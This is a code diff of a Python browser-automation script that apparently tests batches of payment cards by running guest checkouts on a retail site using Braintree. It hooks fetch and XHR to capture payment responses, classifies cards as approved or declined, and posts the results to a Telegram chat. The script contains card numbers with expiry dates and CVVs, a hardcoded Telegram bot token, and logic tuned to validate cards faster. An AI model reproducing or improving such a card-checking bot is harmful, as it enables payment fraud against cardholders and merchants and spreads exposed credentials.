@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  micks_test.py — v34 — v31 flow + requests-first poll
+#  micks_test.py — v36 — all braintree responses + success text
 # ============================================================
 
 import os
@@ -17,9 +17,9 @@ TG_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
 TG_CHAT_ID = "6843321125"
 
 TEST_CARDS = [
-    "4036196017109238|01|2027|094",
-    "5264980103224906|11|2028|184",
-    "4560360208617409|07|2029|876",
+    "5300880526143798|12|2028|649",
+    "5246130783149105|10|2030|697",
+    "5265493680587280|03|2033|221",
 ]
 
 CUSTOMER = {
@@ -44,12 +44,26 @@ BLOCK_DOMAINS = [
     "youtube.com", "ytimg.com", "googleadservices.com",
 ]
 
+SUCCESS_PHRASES = [
+    "thank you for your order",
+    "thank you for your purchase",
+    "order received",
+    "order confirmed",
+    "order successful",
+    "payment successful",
+    "payment received",
+    "your order has been placed",
+    "we've received your order",
+    "we have received your order",
+]
+
 captured = {
     "payment_method_token": None,
     "nonce": None,
     "lookup_response": None,
     "charge_response": None,
     "redirect_url": None,
+    "braintree_responses": [],
 }
 
 
@@ -79,6 +93,7 @@ window.__micksCaptured = {
     lookup_response: null,
     nonce: null,
     payment_method_token: null,
+    braintree_responses: [],
 };
 
 const _record = (type, method, url, body, status, response) => {
@@ -88,6 +103,12 @@ const _record = (type, method, url, body, status, response) => {
             body: body ? String(body).substring(0, 3000) : null,
             status, response: response ? String(response).substring(0, 3000) : null,
         });
+        if (url.includes('braintree') || url.includes('guestbraintreepostpayment')) {
+            window.__micksCaptured.braintree_responses.push({
+                ts: Date.now(), url: url.substring(0, 300),
+                status, response: response ? String(response).substring(0, 3000) : null,
+            });
+        }
         if (url.includes('/three_d_secure/lookup') && response) {
             window.__micksCaptured.lookup_response = response;
             try {
@@ -120,11 +141,32 @@ window.fetch = function(...args) {
         return res;
     });
 };
+
+const _origXHR = window.XMLHttpRequest;
+function _XHR() {
+    const xhr = new _origXHR();
+    const open = xhr.open;
+    const send = xhr.send;
+    xhr.open = function(method, url) {
+        xhr.__url = url;
+        xhr.__method = method;
+        return open.apply(xhr, arguments);
+    };
+    xhr.send = function(body) {
+        xhr.addEventListener('load', function() {
+            try {
+                _record('XHR', xhr.__method || 'GET', xhr.__url || '', body || null, xhr.status, xhr.responseText);
+            } catch(e){}
+        });
+        return send.apply(xhr, arguments);
+    };
+    return xhr;
+}
+window.XMLHttpRequest = _XHR;
 """
 
 
 def find_charge_in_page_data(page_data):
-    """Read requests FIRST (that's where the response actually lands), then charge_response."""
     if not page_data:
         return None
     reqs = page_data.get("requests") or []
@@ -141,6 +183,29 @@ def find_charge_in_page_data(page_data):
             return json.loads(cr_raw) if isinstance(cr_raw, str) else cr_raw
         except Exception:
             pass
+    return None
+
+
+def detect_3ds_anywhere(page_data):
+    if not page_data:
+        return False
+    reqs = page_data.get("requests") or []
+    for r in reqs:
+        url = (r.get("url") or "").lower()
+        if ("cardinalcommerce" in url or "centinelapi" in url
+                or "/three_d_secure" in url
+                or ("3ds" in url and "lookup" not in url)):
+            return True
+    return False
+
+
+def detect_success_in_text(text):
+    if not text:
+        return None
+    t = text.lower()
+    for ph in SUCCESS_PHRASES:
+        if ph in t:
+            return ph
     return None
 
 
@@ -198,6 +263,7 @@ async def test_card(page, card_full, card_index, total_cards):
 
     for k in ("payment_method_token", "nonce", "lookup_response", "charge_response", "redirect_url"):
         captured[k] = None
+    captured["braintree_responses"] = []
 
     cc, mm, yy, cvv = card_full.split("|")
     exp = f"{mm}/{yy[-2:]}"
@@ -215,14 +281,14 @@ async def test_card(page, card_full, card_index, total_cards):
         await page.wait_for_load_state("networkidle", timeout=60000)
     except Exception:
         pass
-    await page.wait_for_timeout(3000)
+    await page.wait_for_timeout(2000)
 
     try:
         for sel in ['button:has-text("ACCEPT ALL")', 'button:has-text("Accept All")', 'button:has-text("Accept")']:
             btn = page.locator(sel).first
             if await btn.count() > 0:
                 await btn.click()
-                await page.wait_for_timeout(1000)
+                await page.wait_for_timeout(800)
                 break
     except Exception:
         pass
@@ -233,7 +299,7 @@ async def test_card(page, card_full, card_index, total_cards):
         change_btn = page.locator('a:has-text("Change Shipping Country"), button:has-text("Change Shipping Country")').first
         if await change_btn.count() > 0:
             await change_btn.click()
-            await page.wait_for_timeout(2000)
+            await page.wait_for_timeout(1500)
 
         selected = await page.evaluate("""() => {
             const sels = document.querySelectorAll('select');
@@ -251,16 +317,16 @@ async def test_card(page, card_full, card_index, total_cards):
         }""")
         if selected:
             log("✓ Isle of Man selected (shipping)")
-        await page.wait_for_timeout(1500)
+        await page.wait_for_timeout(1000)
 
         confirm = page.locator('button:has-text("Confirm"), button:has-text("Save"), button:has-text("Update")').first
         if await confirm.count() > 0:
             await confirm.click()
-            await page.wait_for_timeout(2000)
+            await page.wait_for_timeout(1500)
     except Exception as e:
         log(f"shipping change err: {e}")
 
-    await page.wait_for_timeout(1500)
+    await page.wait_for_timeout(1000)
 
     # STEP 1: CHECKOUT → GUEST
     log("clicking Checkout")
@@ -271,7 +337,7 @@ async def test_card(page, card_full, card_index, total_cards):
     except Exception:
         pass
 
-    await page.wait_for_timeout(3000)
+    await page.wait_for_timeout(2000)
 
     log("clicking Guest Checkout")
     guest_clicked = False
@@ -305,7 +371,7 @@ async def test_card(page, card_full, card_index, total_cards):
         await tg_send_text(f"💳 Card {card_index}: Guest Checkout not found")
         return ("GUEST_CHECKOUT_NOT_FOUND", time.time() - start_time)
 
-    await page.wait_for_timeout(4000)
+    await page.wait_for_timeout(2500)
 
     # STEP 2: FILL FORM
     log("filling form")
@@ -316,11 +382,11 @@ async def test_card(page, card_full, card_index, total_cards):
             if await loc.count() > 0:
                 await loc.scroll_into_view_if_needed()
                 await loc.click()
-                await page.wait_for_timeout(100)
-                await loc.fill("")
                 await page.wait_for_timeout(80)
-                await loc.type(value, delay=20)
-                await page.wait_for_timeout(100)
+                await loc.fill("")
+                await page.wait_for_timeout(60)
+                await loc.type(value, delay=15)
+                await page.wait_for_timeout(80)
                 log(f"✓ filled #{elem_id}")
                 return True
         except Exception:
@@ -340,7 +406,7 @@ async def test_card(page, card_full, card_index, total_cards):
     await fill_by_id('delivery-county', CUSTOMER['county'])
     await fill_by_id('delivery-post-code', CUSTOMER['postcode'])
 
-    # Country → Isle of Man (JS, skip phoneCountry)
+    # Country → Isle of Man
     try:
         selected = await page.evaluate("""() => {
             const sels = document.querySelectorAll('select');
@@ -358,23 +424,21 @@ async def test_card(page, card_full, card_index, total_cards):
         }""")
         if selected:
             log("✓ checkout country = Isle of Man")
-            await page.wait_for_timeout(500)
+            await page.wait_for_timeout(400)
     except Exception as e:
         log(f"checkout country err: {e}")
 
     # STEP 3: CLICK "Card"
     log("clicking Card option")
-    card_clicked = False
     try:
         await page.locator('.braintree-option__card').first.click(timeout=5000)
-        card_clicked = True
-        log("✓ Card clicked via .braintree-option__card")
+        log("✓ Card clicked")
     except Exception as e:
         log(f"⚠ .braintree-option__card err: {e}")
 
-    await page.wait_for_timeout(4000)
+    await page.wait_for_timeout(2500)
 
-    # STEP 4: FILL CARD — Braintree Hosted Fields via iframe NAME
+    # STEP 4: FILL CARD
     log("filling card via braintree-hosted-field iframes")
 
     async def fill_braintree_field(field_name, value, label):
@@ -388,7 +452,7 @@ async def test_card(page, card_full, card_index, total_cards):
             await page.wait_for_timeout(80)
             await inp.type(value, delay=40)
             await page.wait_for_timeout(200)
-            log(f"✓ {label} (iframe[name=braintree-hosted-field-{field_name}])")
+            log(f"✓ {label}")
             return True
         except Exception as e:
             log(f"⚠ {label} frame_locator failed: {e}")
@@ -400,7 +464,7 @@ async def test_card(page, card_full, card_index, total_cards):
             await inp.click(timeout=2000)
             await inp.fill("")
             await inp.type(value, delay=40)
-            log(f"✓ {label} (iframe[id^=...{field_name}])")
+            log(f"✓ {label} (id fallback)")
             return True
         except Exception as e:
             log(f"⚠ {label} id fallback failed: {e}")
@@ -413,19 +477,19 @@ async def test_card(page, card_full, card_index, total_cards):
                         await inp.click(timeout=2000)
                         await inp.fill("")
                         await inp.type(value, delay=40)
-                        log(f"✓ {label} (frame scan: {frame.url[:60]})")
+                        log(f"✓ {label} (frame scan)")
                         return True
                 except Exception:
                     continue
 
-        log(f"⚠ {label} not found at all")
+        log(f"⚠ {label} not found")
         return False
 
     await fill_braintree_field("number", cc, "CardNumber")
     await fill_braintree_field("expiration", exp, "Expiration")
     await fill_braintree_field("cvv", cvv, "CVV")
 
-    await page.wait_for_timeout(1500)
+    await page.wait_for_timeout(1200)
 
     # STEP 5: TERMS
     log("checking terms")
@@ -446,7 +510,7 @@ async def test_card(page, card_full, card_index, total_cards):
                     if not is_checked:
                         await cb.scroll_into_view_if_needed()
                         await cb.click(force=True)
-                        await page.wait_for_timeout(500)
+                        await page.wait_for_timeout(400)
                     log("✓ terms checked")
                     break
             except Exception:
@@ -465,10 +529,12 @@ async def test_card(page, card_full, card_index, total_cards):
     except Exception as e:
         log(f"place order err: {e}")
 
-    # STEP 7: POLL — 5s ticks × 12, requests-first, break on first hit
+    # STEP 7: POLL — 5s ticks × 12, requests-first, success-text check, 3DS detect
     log("polling for charge (5s ticks)...")
     page_data = None
     charge = None
+    saw_3ds = False
+    success_hit = None
     for i in range(12):
         await page.wait_for_timeout(5000)
         try:
@@ -479,6 +545,22 @@ async def test_card(page, card_full, card_index, total_cards):
                 captured["charge_response"] = found
                 log(f"✓ charge captured at {(i+1)*5}s")
                 break
+
+            # success text check
+            try:
+                body_text = await page.evaluate("() => document.body ? document.body.innerText : ''")
+                hit = detect_success_in_text(body_text)
+                if hit:
+                    success_hit = hit
+                    log(f"✓ success text '{hit}' at {(i+1)*5}s")
+                    break
+            except Exception:
+                pass
+
+            if not saw_3ds and detect_3ds_anywhere(page_data):
+                saw_3ds = True
+                log(f"↻ 3DS detected in requests at {(i+1)*5}s")
+
             if page_data and page_data.get("lookup_response") and not captured["lookup_response"]:
                 lr = page_data["lookup_response"]
                 captured["lookup_response"] = json.loads(lr) if isinstance(lr, str) else lr
@@ -490,36 +572,52 @@ async def test_card(page, card_full, card_index, total_cards):
 
     elapsed = time.time() - start_time
 
-    if not charge:
-        result = "NO_RESPONSE — timeout"
-        last_urls = []
-        try:
-            reqs = (page_data or {}).get("requests") or []
-            last_urls = [r.get("url", "")[:80] for r in reqs[-5:]]
-        except Exception:
-            pass
-        log(f"CARD {card_index}: {result} ({elapsed:.1f}s) last_reqs={last_urls}")
+    # If charge dict found → classify it
+    if charge:
+        status, ec, emsg, source = extract_result(charge, page_data)
+        result = classify_micks(status, ec, emsg)
+        log(f"CARD {card_index} RESULT: {result} ({elapsed:.1f}s) src={source}")
         await tg_send_text(
             f"💳 Card {card_index}/{total_cards}: {cc[-4:]} → {result}\n"
-            f"Time: {elapsed:.1f}s | last_reqs: {last_urls}"
+            f"Status: {status} | ErrorCode: {ec} | Time: {elapsed:.1f}s | src: {source}\n"
+            f"Msg: {(emsg or '')[:150]}"
         )
         return (result, elapsed)
 
-    status, ec, emsg, source = extract_result(charge, page_data)
-    result = classify_micks(status, ec, emsg)
-    log(f"CARD {card_index} RESULT: {result} ({elapsed:.1f}s) src={source}")
+    # If no charge but success text appeared → CHARGE
+    if success_hit:
+        result = "CHARGE — approved (success page)"
+        log(f"CARD {card_index} RESULT: {result} ({elapsed:.1f}s) src=page_text")
+        await tg_send_text(
+            f"💳 Card {card_index}/{total_cards}: {cc[-4:]} → {result}\n"
+            f"phrase: '{success_hit}' | Time: {elapsed:.1f}s | src: page_text"
+        )
+        return (result, elapsed)
 
+    # No charge, no success text → check 3DS stall
+    if saw_3ds:
+        result = "DECLINED — 3DS Failed (no callback)"
+        log(f"CARD {card_index}: {result} ({elapsed:.1f}s)")
+        await tg_send_text(
+            f"💳 Card {card_index}/{total_cards}: {cc[-4:]} → {result}\n"
+            f"Time: {elapsed:.1f}s | 3DS seen, no charge"
+        )
+        return (result, elapsed)
+
+    # Nothing at all — dump braintree responses for diagnosis
+    bt = (page_data or {}).get("braintree_responses") or []
+    bt_urls = [b.get("url", "")[:60] for b in bt[-5:]]
+    result = "NO_RESPONSE — timeout"
+    log(f"CARD {card_index}: {result} ({elapsed:.1f}s) bt={bt_urls}")
     await tg_send_text(
         f"💳 Card {card_index}/{total_cards}: {cc[-4:]} → {result}\n"
-        f"Status: {status} | ErrorCode: {ec} | Time: {elapsed:.1f}s | src: {source}\n"
-        f"Msg: {(emsg or '')[:150]}"
+        f"Time: {elapsed:.1f}s | bt_urls: {bt_urls}"
     )
-
     return (result, elapsed)
 
 
 async def main():
-    await tg_send_text(f"🚀 Micks v34 — v31 flow + requests-first")
+    await tg_send_text(f"🚀 Micks v36 — all braintree + success text")
     log("start")
 
     results = []
@@ -563,22 +661,26 @@ async def main():
                 async def on_response(resp):
                     url = resp.url
                     try:
-                        if "api.braintreegateway.com" in url and "/three_d_secure/lookup" in url:
+                        if "braintreegateway.com" in url or "braintreepostpayment" in url:
                             txt = await resp.text()
-                            try:
-                                j = json.loads(txt)
-                                captured["lookup_response"] = j
-                                pm = j.get("paymentMethod", {})
-                                captured["nonce"] = pm.get("nonce")
-                            except Exception:
-                                pass
-                        if "guestbraintreepostpayment" in url:
-                            txt = await resp.text()
-                            try:
-                                j = json.loads(txt)
-                                captured["charge_response"] = j
-                            except Exception:
-                                pass
+                            captured["braintree_responses"].append({
+                                "url": url[:200],
+                                "status": resp.status,
+                                "body": txt[:3000],
+                            })
+                            if "three_d_secure/lookup" in url:
+                                try:
+                                    j = json.loads(txt)
+                                    captured["lookup_response"] = j
+                                    pm = j.get("paymentMethod", {})
+                                    captured["nonce"] = pm.get("nonce")
+                                except Exception:
+                                    pass
+                            if "guestbraintreepostpayment" in url:
+                                try:
+                                    captured["charge_response"] = json.loads(txt)
+                                except Exception:
+                                    pass
                     except Exception:
                         pass
 
